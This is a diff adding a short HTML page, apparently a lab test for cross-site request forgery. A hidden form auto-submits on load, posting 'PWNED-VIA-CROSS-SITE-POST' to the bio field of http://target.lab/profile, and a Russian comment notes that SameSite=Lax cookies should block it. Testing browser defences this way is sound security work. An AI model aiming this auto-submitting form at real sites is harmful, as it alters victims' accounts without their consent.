@@ -1,0 +1,9 @@
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>CSRF POST test</title></head>
+<body>
+<h1>CSRF POST test</h1>
+<p>Авто-отправка POST на /profile (не сработает при SameSite=Lax).</p>
+<form id="f" action="http://target.lab/profile" method="POST">
+<input type="hidden" name="bio" value="PWNED-VIA-CROSS-SITE-POST">
+</form>
+<script>document.getElementById('f').submit();</script>
+</body></html>
